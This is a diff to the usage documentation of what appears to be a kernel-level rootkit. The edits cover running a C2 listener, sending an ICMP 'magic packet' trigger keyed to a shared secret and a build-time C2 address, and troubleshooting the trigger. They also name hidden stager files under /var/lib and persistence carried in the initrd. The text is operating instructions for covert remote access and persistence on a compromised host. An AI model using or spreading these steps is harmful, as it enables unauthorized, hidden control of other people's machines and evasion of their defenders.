@@ -178,9 +178,13 @@ persistence path.
 export TRIGGER_SECRET=<32-char secret from config.mk>
 python3 dist/c2_session.py --listen "$(awk '$1=="C2_PORT"{print $3}' config.mk)"
 
-# From anywhere (must use target's IP as source or run on target):
+# From the C2 host (the trigger only fires when the source IP equals C2_IP;
 sudo -E TRIGGER_SECRET=<32-char secret from config.mk> python3 scripts/trigger.py <target_ip>
 ```
+
+The source check compares `iph->saddr` against the **build-time** `C2_IP`; a
+trigger sent from any other address is ignored. Run it on the C2 host (or
+with that address as the source).
 
 The trigger sends ICMP echo with:
 - ICMP ID: derived from `TRIGGER_SECRET` (`NCH_ICMP_ID`) and rotated
@@ -285,7 +289,7 @@ is the unlock-window sequence above, followed by a reboot.
 **ICMP trigger doesn't fire:**
 - Trigger must be sent as root (raw socket) and from a clock-synced machine
 - Verify `TRIGGER_SECRET` in config.mk matches the module build
-- Verify source IP matches `C2_IP` in config.mk (or run trigger on target itself)
+- Verify the source IP equals the build-time `C2_IP` (run the trigger on the C2 host; a 127.0.0.1 build only fires from localhost)
 - Check the stager/blob names (`/var/lib/.cache_helper`, `/var/lib/.cache_sysdata`; fixed by `persist/install.sh`) and that the initrd carries the loader
 
 
